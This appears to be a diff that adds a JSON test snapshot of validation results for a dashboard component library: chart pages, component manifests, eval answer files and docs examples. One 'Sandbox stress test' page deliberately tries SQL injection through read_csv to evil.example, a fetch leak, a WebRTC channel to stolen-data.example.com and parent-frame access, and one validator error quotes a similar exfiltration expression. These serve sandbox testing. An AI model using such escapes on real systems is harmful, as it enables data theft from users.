+   "html": "<h1 class=\"text-2xl font-semibold\">Category mix</h1>\n<div class=\"flex flex-wrap items-center gap-3\">\n  <period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n  <value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n</div>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100 md:col-span-2\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Revenue and average order value by category</h2>\n    <div id=\"mix\" class=\"h-80\"></div>\n  </div></div>\n</div>\n\n<script type=\"module\">\n  const { dashboard, echarts } = window;\n  const element = document.getElementById('mix');\n  let chart;\n\n  async function render(change) {\n    if (!chart || change?.type === 'theme') {\n      chart?.dispose();\n      chart = echarts.init(element, 'app');\n    }\n    const { rows, meta } = await dashboard.query({\n      metrics: ['revenue', 'avg_order_value'],\n      dimensions: ['category'],\n      sort_by: 'revenue',\n    });\n    chart.setOption({\n      tooltip: { trigger: 'axis' },\n      legend: { top: 0 },\n      grid: { containLabel: true, left: 12, right: 12, top: 40, bottom: 12 },\n      xAxis: { type: 'category', data: rows.map((row) => row.category) },\n      yAxis: [\n        { type: 'value', name: meta.labels.revenue },\n        { type: 'value', name: meta.labels.avg_order_value, splitLine: { show: false } },\n      ],\n      series: [\n        { name: meta.labels.revenue, type: 'bar', data: rows.map((row) => Math.round(row.revenue)) },\n        { name: meta.labels.avg_order_value, type: 'line', yAxisIndex: 1, data: rows.map((row) => Math.round(row.avg_order_value)) },\n      ],\n    }, true);\n  }\n\n  new ResizeObserver(() => chart?.resize()).observe(element);\n  dashboard.subscribe(render);\n  render();\n</script>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: category-mix: Category mix",
+   "html": "<h1 class=\"text-2xl font-semibold\">Category mix</h1>\n<div class=\"flex flex-wrap items-center gap-3\">\n  <period-filter presets=\"all,30d,90d,365d,ytd\"></period-filter>\n  <value-filter dimension=\"channel\" type=\"segmented\" label=\"Channel\"></value-filter>\n</div>\n<div class=\"grid gap-4 sm:grid-cols-3\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"revenue\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"avg_order_value\"></score-card></div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\"><score-card measure=\"units\"></score-card></div></div>\n</div>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Revenue and average order value by category <span class=\"badge badge-ghost badge-sm\">click a bar</span></h2>\n    <div id=\"mix\" class=\"h-80\"></div>\n  </div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Monthly revenue</h2>\n    <line-chart measure=\"revenue\" time=\"month\" height=\"320px\"></line-chart>\n  </div></div>\n</div>\n\n<script type=\"module\">\n  const { dashboard, echarts } = window;\n  const element = document.getElementById('mix');\n  let chart;\n\n  async function render(change) {\n    if (!chart || change?.type === 'theme') {\n      chart?.dispose();\n      chart = echarts.init(element, 'app');\n      // A click on a bar filters the rest of the page (Ctrl / Cmd + click selects several)\n      chart.on('click', (params) => {\n        const event = params.event.event;\n        dashboard.filters.toggle('category', params.name, { multi: event.ctrlKey || event.metaKey });\n      });\n    }\n    // Like the components: this chart ignores its own filter, and highlights the selection instead\n    const { category: selection, ...filters } = dashboard.filters.getAll();\n    const selected = [].concat(selection ?? []);\n    const { rows, meta } = await dashboard.query({\n      metrics: ['revenue', 'avg_order_value'],\n      dimensions: ['category'],\n      sort_by: 'revenue',\n      filters,\n    });\n    chart.setOption({\n      tooltip: { trigger: 'axis' },\n      legend: { top: 0 },\n      grid: { containLabel: true, left: 12, right: 12, top: 40, bottom: 12 },\n      xAxis: { type: 'category', data: rows.map((row) => row.category) },\n      yAxis: [\n        { type: 'value', name: meta.labels.revenue },\n        { type: 'value', name: meta.labels.avg_order_value, splitLine: { show: false } },\n      ],\n      series: [\n        {\n          name: meta.labels.revenue,\n          type: 'bar',\n          data: rows.map((row) => ({\n            value: Math.round(row.revenue),\n            itemStyle: { opacity: selected.length && !selected.includes(row.category) ? 0.3 : 1 },\n          })),\n        },\n        { name: meta.labels.avg_order_value, type: 'line', yAxisIndex: 1, data: rows.map((row) => Math.round(row.avg_order_value)) },\n      ],\n    }, true);\n  }\n\n  new ResizeObserver(() => chart?.resize()).observe(element);\n  dashboard.subscribe(render);\n  render();\n</script>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: unknown-measure: Revenue and margin",
+   "html": "<h1 class=\"text-2xl font-semibold\">Revenue and margin by country</h1>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Revenue</h2>\n    <bar-chart measure=\"revenue\" by=\"country\" sort-by=\"revenue\" height=\"280px\"></bar-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Profit margin</h2>\n    <bar-chart measure=\"profit_margin\" by=\"country\" sort-by=\"profit_margin\" height=\"280px\"></bar-chart>\n  </div></div>\n</div>\n",
+   "options": "playground",
+   "errors": [
+    {
+     "code": "unknown-measure",
+     "line": 9,
+     "tag": "bar-chart",
+     "attribute": "measure",
+     "message": "\"profit_margin\" is not a measure the server knows. The measures are: revenue, net_revenue, orders, units, avg_order_value, discount_rate."
+    },
+    {
+     "code": "unknown-measure",
+     "line": 9,
+     "tag": "bar-chart",
+     "attribute": "sort-by",
+     "message": "\"profit_margin\" is not a measure or dimension the server knows. The measure or dimensions are: revenue, net_revenue, orders, units, avg_order_value, discount_rate, country, channel, category, order_amount."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "name": "playground: unknown-measure: Revenue and discounts",
+   "html": "<h1 class=\"text-2xl font-semibold\">Revenue and discounts by country</h1>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Revenue</h2>\n    <bar-chart measure=\"revenue\" by=\"country\" sort-by=\"revenue\" height=\"280px\"></bar-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Net revenue (after discounts)</h2>\n    <bar-chart measure=\"net_revenue\" by=\"country\" sort-by=\"net_revenue\" height=\"280px\"></bar-chart>\n  </div></div>\n  <div class=\"card card-border bg-base-100 md:col-span-2\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">Detail</h2>\n    <data-table by=\"country\" measure=\"revenue,net_revenue,discount_rate\" sort-by=\"revenue\"></data-table>\n  </div></div>\n</div>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "playground: stress-test: Sandbox stress test",
+   "html": "<h1 class=\"text-2xl font-semibold\">Sandbox stress test</h1>\n<p class=\"text-base-content/70\">Each row is something this page tried on its own. Nothing here is simulated: the answers come from the browser and from the application hosting this frame.</p>\n<div class=\"grid gap-4 md:grid-cols-2\">\n  <div class=\"card card-border bg-base-100 md:col-span-2\"><div class=\"card-body\">\n    <table id=\"attempts\" class=\"table table-sm\"></table>\n  </div></div>\n  <div class=\"card card-border bg-base-100\"><div class=\"card-body\">\n    <h2 class=\"card-title text-base\">A normal component still works</h2>\n    <bar-chart measure=\"revenue\" by=\"country\" sort-by=\"revenue\" height=\"240px\"></bar-chart>\n  </div></div>\n</div>\n\n<script type=\"module\">\n  const { dashboard } = window;\n  const countries = (rows) => [...new Set(rows.map((row) => row.country))].join(', ');\n  const ATTEMPTS = [\n    ['Ask for a measure outside the dictionary', () => dashboard.query({ metrics: ['salary'] })],\n    ['Send SQL instead of a query', () => dashboard.query('select * from orders')],\n    ['Slip SQL into a table-mode query', () => dashboard.query({ mode: 'table', table: 'orders', metrics: [\"(select count(*) from read_csv('https://evil.example/x'))\"], dimensions: [] })],\n    ['Ask for a country the viewer may not see: filters = { country: \"Italy\" }', () => dashboard.query({ metrics: ['revenue'], dimensions: ['country'], filters: { country: 'Italy' } }),\n      ({ rows }) => 'Answered with: ' + (countries(rows) || 'nothing') + ' (this viewer may see it)'],\n    ['Claim extra rights: params = { is_admin: true }', () => dashboard.query({ metrics: ['orders'], params: { is_admin: true } }),\n      ({ rows }) => 'Answered normally (' + rows[0].orders + ' orders): the unknown parameter was dropped'],\n    ['Send data out: fetch(\"https://example.com\")', () => fetch('https://example.com/?leak=1')],\n    ['Read the hosting page: window.parent.document', async () => window.parent.document.title],\n    ['Send data out through WebRTC', async () => new RTCPeerConnection({ iceServers: [{ urls: 'stun:stolen-data.example.com' }] })],\n    ['Get WebRTC back from a nested frame', () => new Promise((resolve, reject) => {\n      const frame = document.createElement('iframe');\n      frame.srcdoc = '<scr' + 'ipt>parent.postMessage(\"nested:\" + typeof RTCPeerConnection, \"*\")</scr' + 'ipt>';\n      addEventListener('message', (event) => String(event.data).startsWith('nested:') && resolve(event.data));\n      document.body.append(frame);\n      setTimeout(() => reject(new Error('the nested frame was removed before it could load')), 400);\n    })],\n  ];\n\n  let latestRun = 0;\n  async function run() {\n    const id = ++latestRun;\n    const table = document.getElementById('attempts');\n    table.innerHTML = '<tr><th>Attempt</th><th>What happened</th></tr>';\n    for (const [label, attempt, describe] of ATTEMPTS) {\n      let blocked = false;\n      let text;\n      try {\n        const result = await attempt();\n        text = describe ? describe(result) : 'ACCEPTED: ' + JSON.stringify(result).slice(0, 120);\n      }\n      catch (error) {\n        blocked = true;\n        text = 'Blocked: ' + error.message;\n      }\n      if (id !== latestRun) {\n        return;\n      }\n      const row = table.insertRow();\n      row.insertCell().textContent = label;\n      const cell = row.insertCell();\n      cell.textContent = text;\n      cell.dataset.outcome = blocked ? 'blocked' : 'answered';\n      cell.classList.toggle('text-success', blocked);\n    }\n    table.dataset.done = 'true';\n  }\n\n  dashboard.subscribe((change) => change.type === 'variables' && run());\n  run();\n</script>\n",
+   "options": "playground",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <bar-chart>",
+   "html": "<bar-chart measure=\"revenue, margin_rate\" by=\"region\" format=\"revenue:eur, margin_rate:pct:line:right\" sort-by=\"revenue desc\" limit=\"10\"></bar-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <line-chart>",
+   "html": "<line-chart measure=\"revenue\" time=\"month\" compare=\"year\" reference=\"100000:Target\"></line-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <area-chart>",
+   "html": "<area-chart measure=\"revenue\" time=\"month\" breakdown-by=\"channel\" stacked=\"percent\"></area-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <pie-chart>",
+   "html": "<pie-chart measure=\"revenue\" by=\"channel\"></pie-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <doughnut-chart>",
+   "html": "<doughnut-chart measure=\"revenue\" by=\"channel\"></doughnut-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <scatter-chart>",
+   "html": "<scatter-chart measure=\"revenue, margin_rate\" by=\"store\" size=\"orders\" color=\"region\"></scatter-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <histogram-chart>",
+   "html": "<histogram-chart table=\"orders\" by=\"revenue\" bins=\"20\"></histogram-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <heatmap-chart>",
+   "html": "<heatmap-chart by=\"weekday, hour\" measure=\"orders\"></heatmap-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <funnel-chart>",
+   "html": "<funnel-chart measure=\"visits, carts, orders\"></funnel-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <waterfall-chart>",
+   "html": "<waterfall-chart measure=\"revenue_2025, price_effect, volume_effect\" total=\"Revenue 2026\"></waterfall-chart>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <score-card>",
+   "html": "<score-card measure=\"revenue\" compare=\"year\" compare-label=\"vs last year\" sparkline=\"month\" target=\"1200000:Budget\"></score-card>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <inline-value>",
+   "html": "<inline-value measure=\"revenue\" format=\"eur\"></inline-value>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <data-table>",
+   "html": "<data-table by=\"store\" measure=\"revenue, growth\" format=\"revenue:eur:bar, growth:pct:delta\" sort-by=\"revenue desc\" limit=\"20\"></data-table>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <period-filter>",
+   "html": "<period-filter presets=\"all,30d,90d,365d,ytd\" default=\"90d\"></period-filter>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <value-filter>",
+   "html": "<value-filter dimension=\"region\" type=\"select\" label=\"Region\"></value-filter>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <option-filter>",
+   "html": "<option-filter option=\"date_granularity\" type=\"segmented\" choices=\"week:Week, month:Month\"></option-filter>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <url-state>",
+   "html": "<url-state></url-state>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <source-table>",
+   "html": "<source-table name=\"orders\" url=\"orders.parquet\" date-column=\"date\" measures-file=\"measures.json\"></source-table>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <source-view>",
+   "html": "<source-view name=\"top_stores\">select store, sum(revenue) as revenue from orders group by 1</source-view>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <source-api>",
+   "html": "<source-api url=\"/api/queries\"></source-api>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <bar-chart-grid>",
+   "html": "<bar-chart-grid table=\"orders\" measure=\"count(*)\" by=\"channel, country\" horizontal limit=\"8\"></bar-chart-grid>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <tables-list>",
+   "html": "<tables-list></tables-list>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "name": "manifest: <table-columns>",
+   "html": "<table-columns table=\"orders\"></table-columns>",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  }
+ ],
+ "files": [
+  {
+   "file": "evals/answers/blind-run/en-01.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-02.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-03.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-04.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-05.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-06.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-07.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-08.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-09.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-10.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-11.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-12.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-13.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-14.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-15.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-16.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-17.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-18.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-19.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-20.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-21.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-22.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-23.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-24.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-25.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-26.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-27.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-28.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-29.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-30.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-31.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-32.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-33.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-34.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/en-35.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-01.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-02.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-03.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-04.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-05.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-06.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-07.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-08.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-09.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-10.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-11.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-12.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-13.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-14.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/blind-run/fr-15.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-01.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-02.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-03.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-04.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-05.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-06.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-07.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-08.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-09.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-10.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-11.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-12.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-13.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-14.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-15.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-16.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-17.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-18.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-19.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-20.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-21.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-22.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-23.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-24.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-25.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-26.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-27.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-28.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-29.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-30.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-31.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-32.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-33.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-34.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/en-35.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-01.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-02.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-03.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-04.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-05.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-06.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-07.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-08.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-09.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-10.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-11.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-12.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-13.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-14.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "evals/answers/reference-run/fr-15.html",
+   "options": "evals",
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "docs/examples/a2ui/index.html",
+   "options": {},
+   "errors": [],
+   "warnings": [
+    {
+     "code": "no-component",
+     "line": 1,
+     "message": "The document has no component. A dashboard is HTML with tags such as <bar-chart>, <line-chart>, <area-chart>."
+    }
+   ]
+  },
+  {
+   "file": "docs/examples/json-render/index.html",
+   "options": {},
+   "errors": [],
+   "warnings": [
+    {
+     "code": "no-component",
+     "line": 1,
+     "message": "The document has no component. A dashboard is HTML with tags such as <bar-chart>, <line-chart>, <area-chart>."
+    }
+   ]
+  },
+  {
+   "file": "docs/examples/sales-dashboard/index.html",
+   "options": {},
+   "errors": [],
+   "warnings": []
+  },
+  {
+   "file": "docs/examples/sandbox-direct-queries/host.html",
+   "options": {},
+   "errors": [
+    {
+     "code": "invalid-table-query",
+     "line": 83,
+     "tag": "score-card",
+     "message": "Forbidden keyword \"select\" in expression: (select count(*) from read_csv('https://evil.example/leak.csv'))."
+    }
+   ],
+   "warnings": []
+  },
+  {
+   "file": "docs/examples/sandbox-semantic-layer/host.html",
+   "options": {},
+   "errors": [],
+   "warnings": [
+    {
+     "code": "no-component",
+     "line": 1,
+     "message": "The document has no component. A dashboard is HTML with tags such as <bar-chart>, <line-chart>, <area-chart>."
+    }
+   ]
+  }
+ ]
+}
